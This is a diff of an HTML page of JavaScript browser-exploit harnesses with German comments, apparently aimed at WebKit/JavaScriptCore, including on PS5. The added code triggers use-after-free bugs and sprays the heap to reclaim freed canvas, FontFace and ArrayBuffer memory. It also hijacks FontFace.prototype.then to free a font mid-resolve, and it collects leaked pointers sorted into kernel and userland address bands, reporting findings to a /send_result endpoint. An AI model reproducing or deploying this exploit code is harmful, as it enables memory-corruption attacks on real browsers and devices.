+        beacon("[CANARY-WTW] t=" + ticks + " wrAlive=" + alive + " fin=" + fin);
+        if (ticks < maxTicks) setTimeout(tick, 1000);
+      }
+      setTimeout(tick, 1000);
+      return "iframe-teardown armed";
+    } catch(e) { return "err:" + (e && e.name); }
+    finally { try { if (frame && frame.parentNode) frame.parentNode.removeChild(frame); } catch(_){} }
+  }
+
+  // --- webcore_same_heap_spray: native 192-B-Klassen exakt in Slotgroesse + attrs-first ---
+  function tSameHeapSpray(){
+    if (!window.KL_V9_FIX || typeof KL_V9_FIX.triggerUAF !== "function") return "no KL_V9_FIX";
+    if (!document.createElement) return "no DOM";
+    var TYPES = ["string", "dommatrix", "gradient"], bag = [], s = "";
+    try {
+      for (var ti = 0; ti < TYPES.length; ti++) {
+        KL_V9_FIX.reset(); KL_V9_FIX.triggerUAF();
+        var alias = window.alias; if (!alias) return s + "no-alias";
+        bag.push(alias);
+        var t = TYPES[ti], i;
+        if (t === "string") { for (i = 0; i < 128; i++) { var st = new Array(752).join("\u0003"); try { st.charCodeAt(751); } catch(_){} bag.push(st); } }
+        else if (t === "dommatrix") { if (typeof DOMMatrix !== "function") { s += t + "=gate "; continue; } for (i = 0; i < 32; i++) bag.push(new DOMMatrix([31000 + i + 0.5, 0, 0, 1, 0, 0])); }
+        else { var gx = document.createElement("canvas").getContext("2d"); for (i = 0; i < 32; i++) { var g = gx.createLinearGradient(0, 0, 1, 1); g.addColorStop(0, "#010101"); bag.push(g); } }
+        var at = "-";
+        try { var cs = alias.getContextAttributes(); at = (cs.alpha ? 1 : 0) + "/" + (cs.desynchronized ? 1 : 0) + "/" + (cs.willReadFrequently ? 1 : 0) + "/" + String(cs.colorSpace); } catch(e) { at = "ERR:" + (e && e.name); }
+        var lw = "-"; try { lw = String(alias.lineWidth).slice(0, 12); } catch(e) { lw = "ERR:" + (e && e.name); }
+        s += t + "={attrs:" + at + ",lw:" + lw + "} ";
+      }
+      beacon("[CANARY-SHS] " + s);
+      return s;
+    } finally { try { KL_V9_FIX.reset(); } catch(_){} bag.length = 0; }
+  }
+
+  // --- stale_view_iframe: Ziel im about:blank-Realm, Parent haelt nur WeakRef/FinReg,
+  //     Realm teardownen, GC-Turns, dann Stale-View-Pruefung (Laenge/Marker/Bytes) ---
+  // Ehrlich: eine echte stale View braucht einen C++-Raw-Pointer; aus JS ist hier nur
+  // wrAlive/Finalizer plus ein realm-gehaltener Getter pruefbar.
+  function tStaleViewIframe(){
+    if (!document.body || typeof WeakRef !== "function") return "no WeakRef";
+    var frame = null, wr = null, fin = 0, famGet = null, series = [];
+    try {
+      frame = document.createElement("iframe"); frame.style.display = "none"; document.body.appendChild(frame);
+      var win = frame.contentWindow;
+      if (!win) return "no iframe window";
+      var made = [], variants = [];
+      try { if (typeof win.FontFace === "function") { var f = new win.FontFace("p1242e_sv", "local(Arial)"); try { win.document.fonts.add(f); } catch(_){} made.push(f); variants.push("fontface"); if (win.FontFace.prototype && Object.getOwnPropertyDescriptor(win.FontFace.prototype, "family")) famGet = Object.getOwnPropertyDescriptor(win.FontFace.prototype, "family").get; } } catch(_){}
+      try { if (typeof win.DOMMatrix === "function") { made.push(new win.DOMMatrix([1.5, 2.5, 3.5, 4.5, 5.5, 6.5])); variants.push("dommatrix"); } } catch(_){}
+      try { if (typeof win.ImageData === "function") { made.push(new win.ImageData(16, 12)); variants.push("imagedata"); } } catch(_){}
+      // Varianten mit Feature-Gates
+      try { if (typeof win.ImageBitmapRenderingContext === "function") { var c1 = win.document.createElement("canvas"); var b1 = c1.getContext("bitmaprenderer"); if (b1 && typeof b1.transferToImageBitmap === "function") { b1.transferToImageBitmap(); variants.push("transferToImageBitmap"); } } } catch(_){}
+      try { if (typeof win.OffscreenCanvas === "function") { var c2 = win.document.createElement("canvas"); c2.getContext("2d"); if (typeof c2.transferControlToOffscreen === "function") { c2.transferControlToOffscreen(); variants.push("transferControlToOffscreen"); } } } catch(_){}
+      if (!made.length) return "no target in iframe";
+      wr = new win.WeakRef(made[0]);
+      try { new win.FinalizationRegistry(function(){ fin++; }).register(made[0], "t"); } catch(_){}
+      var nM = made.length;
+      made.length = 0;
+      try { frame.parentNode.removeChild(frame); frame = null; } catch(_){}
+      var ticks = 0, maxTicks = 4;
+      function pressure(){ var k = []; for (var i = 0; i < 6; i++) { try { k.push(new ArrayBuffer(524288)); } catch(_){} } try { if (typeof structuredClone === "function") k.push(structuredClone({ a: new Array(2048).fill(2.5) })); } catch(_){} k.length = 0; }
+      function tick(){
+        ticks++; pressure();
+        var cur = null, alive = 0, rd = [];
+        try { cur = wr.deref(); alive = cur ? 1 : 0; } catch(_) { rd.push("deref=ERR"); }
+        if (cur) {
+          try { rd.push("fam=" + (famGet ? String(famGet.call(cur)) : "-")); } catch(e) { rd.push("fam=ERR:" + (e && e.name)); }
+          try { rd.push("len=" + cur.data.length); } catch(_){}
+          cur = null;
+        }
+        series.push("t" + ticks + ":wr=" + alive + ":fin=" + fin);
+        beacon("[CANARY-SV] t=" + ticks + " wrAlive=" + alive + " fin=" + fin + " " + rd.join(" "));
+        if (ticks < maxTicks) { setTimeout(tick, 1000); return; }
+        beacon("[CANARY-SV] series " + series.join(" ") + " variants=" + variants.join(",") + " staleView=" + (alive === 0 ? "wr-dead(no-js-view)" : "wr-alive"));
+      }
+      setTimeout(tick, 1000);
+      return "armed made=" + nM + " variants=" + variants.join(",");
+    } catch(e) { return "err:" + (e && e.name); }
+    finally { try { if (frame && frame.parentNode) frame.parentNode.removeChild(frame); } catch(_){} }
+  }
+
+  // --- multioffset_scan: sichere Feld-Reihenfolge auf dem reclamten canvas-ctx + Gradient-Widerspruch ---
+  // attrs zuerst, dann String-/Double-Felder in fester Reihenfolge; keine Methoden, kein
+  // getImageData/drawImage. Danach Fremd-Spray derselben libpas-Klasse und Marker erneut lesen.
+  function tMultiOffset(){
+    if (!window.KL_V9_FIX || typeof KL_V9_FIX.triggerUAF !== "function") return "no KL_V9_FIX";
+    if (!document.createElement) return "no DOM";
+    var bag = [], MB = 33000, out = [], hits = [];
+    function bits(v){ var b = new ArrayBuffer(8), f = new Float64Array(b), u = new Uint32Array(b); f[0] = Number(v); return { lo: u[0] >>> 0, hi: u[1] >>> 0 }; }
+    function hx(v){ var q = bits(v); return ("00000000" + q.hi.toString(16)).slice(-8) + ("00000000" + q.lo.toString(16)).slice(-8) + "[" + (classifyList(q.lo, q.hi) || "-") + "]"; }
+    function rd(n, fn){
+      try { if (window.KLT) window.KLT.stage("mo:" + n); } catch(_){}
+      kfStage("mo.step", { n: n });
+      try { var v = fn(); out.push(n + "=" + hx(v)); var q = bits(v); if (classifyList(q.lo, q.hi)) hits.push(n); }
+      catch(e) { out.push(n + "=ERR:" + (e && e.name)); }
+    }
+    try {
+      beacon("[CANARY-RISK] multioffset_scan: Feld-Reads auf reclamtem Slot koennen Page toeten (KLT-Stage mo:<n>)");
+      KL_V9_FIX.reset(); KL_V9_FIX.triggerUAF();
+      var alias = window.alias; if (!alias) return "no alias";
+      bag.push(alias);
+      var spray = [];
+      for (var i = 0; i < 32; i++) { var c = document.createElement("canvas"); c.width = 8; c.height = 8; var x = c.getContext("2d"); if (x) { try { x.lineWidth = MB + i; } catch(_){} spray.push({ c: c, x: x }); bag.push(x, c); } }
+      var lw = null; try { lw = alias.lineWidth; } catch(_){}
+      var idx = (typeof lw === "number" && lw >= MB && lw < MB + 32) ? Math.round(lw - MB) : -1;
+      out.push("reclaimIdx=" + idx);
+      rd("attrs", function(){ var s = alias.getContextAttributes(); return (s.alpha ? 1 : 0) + (s.desynchronized ? 2 : 0) + (s.willReadFrequently ? 4 : 0); });
+      rd("fillStyle", function(){ return alias.fillStyle; });
+      rd("lineWidth", function(){ return alias.lineWidth; });
+      rd("globalAlpha", function(){ return alias.globalAlpha; });
+      rd("miterLimit", function(){ return alias.miterLimit; });
+      rd("lineDashOffset", function(){ return alias.lineDashOffset; });
+      rd("shadowBlur", function(){ return alias.shadowBlur; });
+      rd("shadowX", function(){ return alias.shadowOffsetX; });
+      rd("shadowY", function(){ return alias.shadowOffsetY; });
+      rd("ta", function(){ return alias.getTransform().a; });
+      rd("tb", function(){ return alias.getTransform().b; });
+      rd("tc", function(){ return alias.getTransform().c; });
+      rd("td", function(){ return alias.getTransform().d; });
+      rd("te", function(){ return alias.getTransform().e; });
+      rd("tf", function(){ return alias.getTransform().f; });
+      rd("dash0", function(){ var d = alias.getLineDash(); return d.length ? d[0] : 0; });
+      // Gradient-Widerspruch: Fremd-Spray derselben libpas-Klasse, Marker erneut lesen
+      var before = null; try { before = alias.lineWidth; } catch(_){}
+      for (i = 0; i < 128; i++) { var s = new Array(753).join("\u0004"); try { s.charCodeAt(751); } catch(_){} bag.push(s); }
+      try { if (typeof DOMMatrix === "function") for (i = 0; i < 32; i++) bag.push(new DOMMatrix([33000 + i + 0.5, 0, 0, 1, 0, 0])); } catch(_){}
+      var after = null; try { after = alias.lineWidth; } catch(_){}
+      out.push("markerBefore=" + String(before).slice(0, 12) + " after=" + String(after).slice(0, 12));
+      beacon("[CANARY-MO] " + out.join(" | ") + " classHits=" + (hits.length ? hits.join(",") : "-"));
+      return "hits=" + hits.length + " idx=" + idx;
+    } finally { try { KL_V9_FIX.reset(); } catch(_){} bag.length = 0; }
+  }
+
   var ARMS = { bug_262616: t262616, bug_263794: t263794, cve_2023_42950: t42950, cve_2024_23213: t23213,
                svg_smil_removal: tSvgSmil, css_transition_reentrancy: tCssTransition, rab_transfer_race: tRabTransfer,
                waapi_reentrancy: tWaapi, svguse_filter_refs: tSvgUseFilter, range_selection_exec: tRangeSelection,
@@ -7990,10 +9384,18 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
                xml_lxgrow: tXmlLxGrow, tzone_location: tTzoneLocation, error_instance: tErrorInstance,
                fontface_status: tFontfaceStatus, cve_40447: tCve40447, motosquid_arw: tMotosquid,
                ab_vs_webcore: tAbVsWebcore, moto_free_check: tMotoFree,
-               paint_uaf: tPaintUaf, worker_font_uaf: tWorkerFontUaf, style_builder_reent: tStyleBuilder,
+               paint_uaf: tPaintUaf, worker_font_uaf: tWorkerFontUaf, worker_font_uaf_carrier: tWorkerFontCarrier, style_builder_reent: tStyleBuilder,
                moto_webcore: tMotoWebcore, weakptr_write: tWeakptrWrite, weakptr_sweep: tWeakptrSweep,
                shadow_font_then: tShadowFontThen, gc_races: tGcRaces, fillstyle_canary: tFillstyle, fillstyle_min: tFillstyleMin,
-               fillstyle_size: tFillstyleSize, imagedata_residual: tImageDataResidual, path2d_reclaim: tPath2dReclaim };
+               fillstyle_size: tFillstyleSize, imagedata_residual: tImageDataResidual, path2d_reclaim: tPath2dReclaim,
+               state_corrupt: tStateCorrupt, state_corrupt_control: tStateCorruptControl, state_corrupt_v2: tStateCorruptV2, v25007: tV25007, v25008: tV25008,
+               v25009: function(){ return tMutationReent("v25009"); }, v25010: function(){ return tMutationReent("v25010"); },
+               v25011: function(){ return tMutationReent("v25011"); }, v25012: function(){ return tMutationReent("v25012"); },
+               v25013: function(){ return tMutationReent("v25013"); }, v25014: tV25014, v25015: tV25015, v25016: tV25016, v25017: tV25017, marker_rip_oracle: tMarkerRipOracle, w2_pattern_resize: tW2PatternResize, e4_read_control: tE4ReadControl, v25071: tV25071, serializer_reentrancy_uaf: tSerializerReentrancy, wrapper_teardown: tWrapperTeardown, neighbor_oob: tNeighborOob,
+               header_desync: tHeaderDesync, stringimpl_read: tStringimplRead,
+               backing_fields: tBackingFields, native_reclaim: tNativeReclaim,
+               backing_fields_deep: tBackingDeep, byte_read_channel: tByteRead, worker_teardown: tWorkerTeardown, webcore_same_heap_spray: tSameHeapSpray,
+               stale_view_iframe: tStaleViewIframe, multioffset_scan: tMultiOffset };
   // KLF-Instrumentierung: Pass-through-Wrapper, Signatur (name, id) bleibt erhalten
   try { if (window.KLF && window.KLF.instrument) for (var armId in ARMS) ARMS[armId] = window.KLF.instrument("canary." + armId, ARMS[armId]); } catch(_){}
 
@@ -8309,7 +9711,7 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
       } else if (type === "canvas-ctx") {
         var cc = cv(1, 1), xx = cx(cc);
         if (!xx) return { err: "no-ctx", size: -1, keep: null };
-        try { xx.lineWidth = base + 3.5; } catch(_){}
+        try { xx.lineWidth = base; } catch(_){}
         keep = [xx, cc]; size = 768;
       }
     } catch(e) { err = e && e.name; }
@@ -8323,6 +9725,16 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
   function scanCell(cls, type, cellIdx){
     var base = 10000 + cellIdx * 100;
     var row = { cls: cls, obj: type, size: -1, reclaim: "n/a", marker: "-" };
+    // Same-Type nur, wenn die Objektgroesse zur Klassen-Zelle passt (libpas index = ceil(size/16)).
+    var sameType = (type === "canvas-ctx") ? (cls === 768) : (type === "gradient") ? (cls === 1536) : (type === "path2d") ? (cls === 640) : (type === "string" || type === "imagedata");
+    row.sameType = sameType; row.crossSize = !sameType;
+    if (type === "ab") {
+      // AB-Backing liegt im Gigacage - dokumentierte Kontrolle, kein UAF/Reclaim-Versuch
+      row.marker = "gigacage-control";
+      classState.rows.push(row); saveClassState();
+      beacon("[CVS-CLASS] cls=" + cls + " obj=ab size=-1 reclaim=n/a marker=gigacage-control");
+      return;
+    }
     try { if (window.KLT) window.KLT.stage("cvs:class:" + cls + ":" + type); } catch(_){}
     var made = makeSized(cls, type, base);
     if (made.err || !made.keep) {
@@ -8348,6 +9760,7 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
       var mi = markerIndex(lw, base);
       row.marker = String(lw).slice(0, 18) + (mi >= 0 ? " idx=" + mi : "");
       row.reclaim = (mi >= 0) ? "yes" : "no";
+      if (type === "canvas-ctx" && typeof lw === "number" && (lw % 1) !== 0) { row.artifact = "fractional-marker"; beacon("[CVS-CLASS] ARTIFACT cls=" + cls + " obj=canvas-ctx lw=" + lw); }
       if (mi >= 0) beacon("[CVS-CLASS] RECLAIM cls=" + cls + " obj=" + type + " markerIdx=" + mi);
     } catch(e) {
       row.marker = "read:" + (e && e.name);
@@ -8370,8 +9783,15 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
       scanCell(cells[i][0], cells[i][1], idx);
       ran++;
     }
-    var sum = { source: classState.source, classes: sizeList.length, cells: cells.length, ran: ran, cursor: classState.cursor, rows: classState.rows.length, yes: 0 };
-    for (i = 0; i < classState.rows.length; i++) if (classState.rows[i].reclaim === "yes") sum.yes++;
+    var sum = { source: classState.source, classes: sizeList.length, cells: cells.length, ran: ran, cursor: classState.cursor, rows: classState.rows.length,
+                yes: 0, sameTypeHits: 0, crossSize: 0, artifactReads: 0 };
+    for (i = 0; i < classState.rows.length; i++) {
+      var rr = classState.rows[i];
+      if (rr.reclaim === "yes") sum.yes++;
+      if (rr.sameType && rr.reclaim === "yes") sum.sameTypeHits++;
+      if (rr.crossSize) sum.crossSize++;
+      if (rr.artifact) sum.artifactReads++;
+    }
     beacon("[CVS-CLASS] SUMMARY tag=" + tag + " " + JSON.stringify(sum));
     return sum;
   }
@@ -11733,9 +13153,6 @@ function sfRun(cfg){
     out.family = fam;
     var ff = new FontFace(fam, 'local("' + local + '")');
     try { document.fonts.add(ff); } catch(e) { out.errs.push("fonts.add: " + (e && e.message || e)); }   // FontFaceSet -> CSSFontFaceSet -> CSSSegmentedFontFace
-    // load() startet den Font-Load: local()-Quelle setzt den Status SYNCHRON -> iterateClients -> resolve -> Get(then)
-    try { document.fonts.load('10px "' + fam + '"', 'a'); } catch(e) { out.errs.push("fonts.load: " + (e && e.message || e)); }
-    try { ff.loaded; } catch(_){}                              // DeferredPromise materialisieren, sonst kein Get(then)
     var bag = [], busy = false, armed = true;
     var proto = FontFace.prototype;
     var saved = Object.getOwnPropertyDescriptor(proto, "then");
@@ -11759,6 +13176,9 @@ function sfRun(cfg){
       finally { busy = false; }
       return undefined;                                        // kein thenable Job
     }});
+    // FIX: load() erst NACH dem Bewaffnen - der Then-Zugriff des Resolve muss in unser Fenster fallen
+    try { document.fonts.load('10px "' + fam + '"', 'a'); } catch(e) { out.errs.push("fonts.load: " + (e && e.message || e)); }
+    try { ff.loaded; } catch(_){}                              // DeferredPromise materialisieren, sonst kein Get(then)
     try { cx.font = '10px "' + fam + '"'; cx.measureText("a"); }
     catch(e) { out.errs.push("outer: " + (e && e.message || e)); }
     finally {
@@ -12435,6 +13855,34 @@ try {
   }
 } catch(_){}
 
+// Copyright KernelKatio
+// KL_PTR_HUNTER: Pointer-Hunter-Sammelliste - alle bisherigen Readbacks einsammeln und nach Band klassifizieren.
+// Baender (aus rev009/NM-Findings): PS5-Userland 0x0000000X, JSC 0x00000010, macOS-Userland 0x00007ffx, Kernel 0xffff8...
+function bandOfHex(hex){
+  try {
+    var hi = parseInt(String(hex).replace(/^0x/, "").slice(0, 8), 16);
+    if (hi >= 0xffff8000) return "kernel";
+    if (hi >= 0x00007ff0 && hi <= 0x00007fff) return "macos-userland";
+    if (hi === 0x00000010) return "jsc";
+    if (hi >= 0x00000001 && hi <= 0x0000000f) return "ps5-userland";
+  } catch(_){}
+  return "unknown";
+}
+function ptrFindings(){
+  var out = [];
+  for (var ri = 0; ri < state.results.length; ri++) {
+    var r = state.results[ri] || {};
+    var push = function(list, trusted){
+      (list || []).forEach(function(p){
+        out.push({ run: ri, ts: r.ts || null, aliasKind: r.aliasKind || null, field: p.field, hex: p.hex, band: bandOfHex(p.hex), trusted: trusted });
+      });
+    };
+    push(r.ptrLike, true);
+    push(r.ptrLikeUnreliable, false);
+  }
+  return out;
+}
+
 window.PointerProbe = {
   version: VERSION,
   run: run,
@@ -12476,6 +13924,8 @@ window.PointerProbe = {
     });
   },
   clear: function(){ state.results = []; state.log = []; scanState.hits = []; scanState.ptrLike = []; pairState.result = null; return { cleared: true }; },
+  ptrFindings: ptrFindings,
+  ptrBand: bandOfHex,
   d2hex: d2hex
 };
 try {
@@ -12491,6 +13941,9 @@ try {
   window.Registry.pointer_probe_status = function(){ return window.PointerProbe.status(); };
   window.Registry.pointer_probe_scan_status = function(){ return window.PointerProbe.scanStatus(); };
   window.Registry.pointer_probe_results = function(){ return state.results; };
+  window.Registry.pointer_probe_ptrfindings = function(){ return ptrFindings(); };
+  window.Registry.kl_ptr_findings = function(){ return ptrFindings(); };
+  window.KL_PTR_HUNTER = { version: "v1", findings: ptrFindings, band: bandOfHex, d2hex: d2hex };
   window.Registry.pointer_probe_daz = function(o){ return dazCheck(o); };
   window.Registry.pointer_probe_pair = function(lane, o){ return pairScan(lane, o); };
 } catch(_){}
@@ -12658,6 +14111,197 @@ slog("STATE-BUFFER-PROBE loaded (" + VERSION + ")");
 })();
 </script>
 <!-- KL_STATE_BUFFER_PROBE_END -->
+
+<!-- KL_V24970_CARRIER_CENSUS_START -->
+<script>
+/*
+ * Copyright KernelKatio
+ * KL_V24970 / KL_V24971 - FontFace-Thenable Carrier-Census (+ Late-Use-Variante)
+ */
+(function(){
+"use strict";
+if (window.KL_V24970) return;
+var VERSION = "v1";
+var KEY = "kl_v24970_results";
+var state = { running: false, phase: "idle", results: [], log: [] };
+var _cur = null;
+
+function slog(msg){
+  state.log.push("[" + new Date().toLocaleTimeString() + "] " + msg);
+  if (state.log.length > 100) state.log.shift();
+  try { if (window.KLGuard && KLGuard.log) { KLGuard.log("[V24970] " + msg); return; } } catch(_){}
+  try { console.log("[V24970] " + msg); } catch(_){}
+}
+function beacon(obj){
+  var body;
+  try { body = JSON.stringify(obj); } catch(_) { body = String(obj); }
+  try { if (navigator.sendBeacon) { navigator.sendBeacon("/send_result", body); return true; } } catch(_){}
+  return false;
+}
+function hex32(v){ return ("00000000" + (v >>> 0).toString(16)).slice(-8); }
+function hex64(hi, lo){ return "0x" + hex32(hi) + hex32(lo); }
+
+// Winner-Praedikat (Kraken): ptr@104 high word 0x10, nonzero @88.
+function classify(view){
+  var dv = new DataView(view.buffer, view.byteOffset, view.byteLength);
+  var p58lo = dv.getUint32(0x58, true), p58hi = dv.getUint32(0x5c, true);
+  var p68lo = dv.getUint32(0x68, true), p68hi = dv.getUint32(0x6c, true);
+  var st    = dv.getUint32(0x82, true);
+  var idlo  = dv.getUint32(0xa8, true), idhi = dv.getUint32(0xac, true);
+  var winner = (p68hi === 0x10) && (p58lo !== 0 || p58hi !== 0);
+  var nonzero = (p58lo | p58hi | p68lo | p68hi | st | idlo | idhi) !== 0;
+  return { winner: winner, nonzero: nonzero,
+           p58: hex64(p58hi, p58lo), p68: hex64(p68hi, p68lo),
+           status: "0x" + hex32(st), id: hex64(idhi, idlo) };
+}
+
+function persist(){
+  try { localStorage.setItem(KEY, JSON.stringify(state.results.slice(-40))); } catch(_){}
+}
+
+function scanBag(bag){
+  var hits = [], partial = 0;
+  for (var i = 0; i < bag.length; i++) {
+    var c;
+    try { c = classify(bag[i]); } catch(e) { continue; }
+    if (c.winner) hits.push({ idx: i, p58: c.p58, p68: c.p68, status: c.status, id: c.id });
+    else if (c.nonzero) partial++;
+  }
+  return { hits: hits, partial: partial };
+}
+
+function finish(entry){
+  entry.phase = "done";
+  state.results.push(entry);
+  if (state.results.length > 40) state.results.shift();
+  state.phase = "done";
+  persist();
+  beacon({ tag: "[V24970]", phase: entry.phase, sprayed: entry.sprayed, hits: entry.hits.length,
+           partial: entry.partial, fontsBefore: entry.fontsBefore, fontsAfter: entry.fontsAfter,
+           first: entry.hits[0] || null, errs: entry.errs });
+  slog("done sprayed=" + entry.sprayed + " hits=" + entry.hits.length + " partial=" + entry.partial);
+}
+
+function run(cfg){
+  cfg = cfg || {};
+  if (state.running) return { err: "already running" };
+  var count = (typeof cfg.count === "number" && cfg.count > 0) ? cfg.count : 2000;
+  var slice = (typeof cfg.slice === "number" && cfg.slice > 0) ? cfg.slice : 200;
+  var delay = (typeof cfg.delay === "number") ? cfg.delay : 5;
+  var postMs = (typeof cfg.postMs === "number") ? cfg.postMs : 100;
+  state.running = true;
+  state.phase = "trigger";
+  var fam = "v24970_" + Date.now().toString(36);
+  var entry = { ts: new Date().toISOString(), family: fam, phase: "init", sprayed: 0,
+                hits: [], partial: 0, fontsBefore: null, fontsAfter: null, errs: [] };
+
+  var st = document.createElement("style");
+  st.textContent = "@font-face{font-family:'" + fam + "';src:local(Arial);}";
+  try { document.head.appendChild(st); } catch(e) { entry.errs.push("style"); state.running = false; return entry; }
+  try { entry.fontsBefore = document.fonts.size; } catch(_){}
+  var ff = null;
+  try { document.fonts.forEach(function(f){ if (f.family && f.family.indexOf(fam) !== -1) ff = f; }); } catch(_){}
+  if (!ff) { entry.errs.push("noFF"); state.running = false; state.phase = "noFF"; return entry; }
+
+  _cur = { target: ff, entry: entry, styleEl: st, n: 0, cfg: cfg };
+  state.phase = "fonts.load";
+  try {
+    var p = document.fonts.load("12px " + fam, "A");
+    if (p && p.then) p.then(function(){ state.phase += "|ok"; }, function(){ state.phase += "|rej"; });
+  } catch(e) { entry.errs.push("load"); }
+
+  setTimeout(function(){
+    if (_cur && _cur.target === ff) {
+      try { var _t = ff.then; } catch(e) { entry.errs.push("manual_then"); }
+    }
+  }, delay);
+
+  return entry;
+}
+
+// Getter-Kette: unser Getter nur fuer unser Ziel, sonst den vorherigen Getter durchreichen.
+try {
+  var prevDesc = Object.getOwnPropertyDescriptor(FontFace.prototype, "then");
+  Object.defineProperty(FontFace.prototype, "then", { configurable: true, get: function(){
+    var cur = _cur;
+    if (cur && this === cur.target) {
+      var c = cur;
+      c.n++;
+      if (c.n === 1) {
+        var se = c.styleEl; c.styleEl = null;
+        try { if (se && se.parentNode) se.parentNode.removeChild(se); } catch(_){}
+        try { document.fonts.delete(this); } catch(_){}
+        try { c.entry.fontsAfter = document.fonts.size; } catch(_){}
+        try { document.body.offsetHeight; } catch(_){}
+        _cur = null;
+        startSpray(c.entry, c.cfg, c.target);
+      }
+      return undefined;
+    }
+    if (prevDesc && prevDesc.get) return prevDesc.get.call(this);
+    return undefined;
+  }});
+} catch(e){ slog("then-patch failed: " + (e && e.message || e)); }
+
+function startSpray(entry, cfg, target){
+  cfg = cfg || {};
+  state.phase = "spraying";
+  // V24971 (late-use): erzwingt check()/loaded/display VOR dem Spray, falls der
+  // Engine-Writeback spaeter als unser Capture kommt.
+  if (cfg.lateUse && target) {
+    try { document.fonts.check("12px " + entry.family, "A"); } catch(e){ entry.errs.push("late.check"); }
+    try { var _ld = target.loaded; } catch(e){ entry.errs.push("late.loaded"); }
+    try { var _dp = target.display; } catch(e){ entry.errs.push("late.display"); }
+    entry.lateUse = true;
+  }
+  var bag = [];
+  window._v24970_abs = bag;
+  var count = (typeof cfg.count === "number" && cfg.count > 0) ? cfg.count : 2000;
+  var slice = (typeof cfg.slice === "number" && cfg.slice > 0) ? cfg.slice : 200;
+  var postMs = (typeof cfg.postMs === "number") ? cfg.postMs : 100;
+  var i = 0;
+  (function tick(){
+    var end = Math.min(i + slice, count);
+    try {
+      for (; i < end; i++) { var ab = new ArrayBuffer(192); bag.push(new Uint8Array(ab)); }
+    } catch(e) { entry.errs.push(String((e && e.message) || e)); i = count; }
+    if (i < count) { setTimeout(tick, 0); return; }
+    entry.sprayed = bag.length;
+    state.phase = "scanning";
+    setTimeout(function(){
+      var sc = scanBag(bag);
+      entry.hits = sc.hits;
+      entry.partial = sc.partial;
+      sc.hits.forEach(function(h){
+        beacon({ tag: "[V24970-WINNER]", idx: h.idx, p58: h.p58, p68: h.p68, status: h.status, id: h.id });
+      });
+      finish(entry);
+      state.running = false;
+    }, postMs);
+  })();
+}
+
+window.KL_V24970 = {
+  version: VERSION,
+  run: run,
+  classify: classify,
+  scanBag: scanBag,
+  status: function(){ return { version: VERSION, running: state.running, phase: state.phase, results: state.results.length, logTail: state.log.slice(-6) }; },
+  results: function(){ return state.results; },
+  stored: function(){ try { return JSON.parse(localStorage.getItem(KEY) || "[]"); } catch(e){ return []; } },
+  clear: function(){ state.results = []; state.log = []; try { localStorage.removeItem(KEY); } catch(_){} return { cleared: true }; }
+};
+try {
+  window.Registry = window.Registry || {};
+  window.Registry.kl_v24970_run = function(o){ return run(o); };
+  window.Registry.kl_v24971_run = function(o){ return run(Object.assign({}, o || {}, { lateUse: true })); };
+  window.Registry.kl_v24970_status = function(){ return window.KL_V24970.status(); };
+  window.Registry.kl_v24970_results = function(){ return state.results; };
+} catch(_){}
+slog("KL_V24970-CARRIER-CENSUS loaded (" + VERSION + ")");
+})();
+</script>
+<!-- KL_V24970_CARRIER_CENSUS_END -->
 
 <!-- KL_OOB_PROBE_START -->
 <script>
